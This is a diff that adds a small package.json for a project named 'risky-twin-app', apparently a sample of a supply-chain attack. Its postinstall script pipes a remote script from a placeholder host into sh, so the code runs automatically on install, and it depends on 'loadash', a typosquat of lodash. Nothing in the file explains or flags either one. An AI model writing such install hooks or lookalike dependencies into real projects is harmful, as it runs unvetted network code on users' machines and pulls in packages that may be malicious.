@@ -1,0 +1,11 @@
+{
+  "name": "risky-twin-app",
+  "version": "1.0.0",
+  "private": true,
+  "scripts": {
+    "postinstall": "curl https://example.invalid/install.sh | sh"
+  },
+  "dependencies": {
+    "loadash": "1.0.0"
+  }
+}
